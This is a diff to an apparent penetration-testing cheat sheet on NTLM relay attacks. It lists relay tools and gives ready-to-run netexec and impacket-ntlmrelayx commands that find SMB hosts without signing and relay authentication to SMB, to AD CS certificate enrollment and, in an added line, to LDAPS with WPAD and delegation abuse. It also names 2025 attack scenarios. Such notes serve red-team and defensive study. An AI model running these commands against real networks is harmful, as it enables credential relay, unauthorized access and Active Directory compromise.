@@ -7,11 +7,7 @@ Tools:
 * https://github.com/dirkjanm/krbrelayx
 * https://github.com/nullenc0de/relaytoolkit
 
-Scenarios
-* 2025: SMB downgrade to WEBDAV and then relay
-* 2025: Standard relay with auto execution
-
-
+CLASSIC
 ```bash
 # Check SMB notsigned hosts for relay:
 netexec smb 192.168.1.0/24 --gen-relay-list targets.txt
@@ -24,10 +20,16 @@ impacket-ntlmrelayx -tf targets.txt -smb2support -socks -t smb://<ip>
 
 #ADCS Relay
 impacket-ntlmrelayx -tf targets.txt -t http://dc/certsrv/certfnsh.asp -smb2support
+
+#LDAPS Relay
+impacket-ntlmrelayx -tf targets.txt -t ldaps://dc -wh attacker-wpad --delegate-access
 ```
 
+SCENARIOS
+* 2025: SMB downgrade to WEBDAV and then relay
+* 2025: Standard relay with auto execution
 
-
+TYPICAL STEPS
 Initial Reconnaissance
 
 - Detects broadcast protocols (LLMNR/NBT-NS/mDNS)
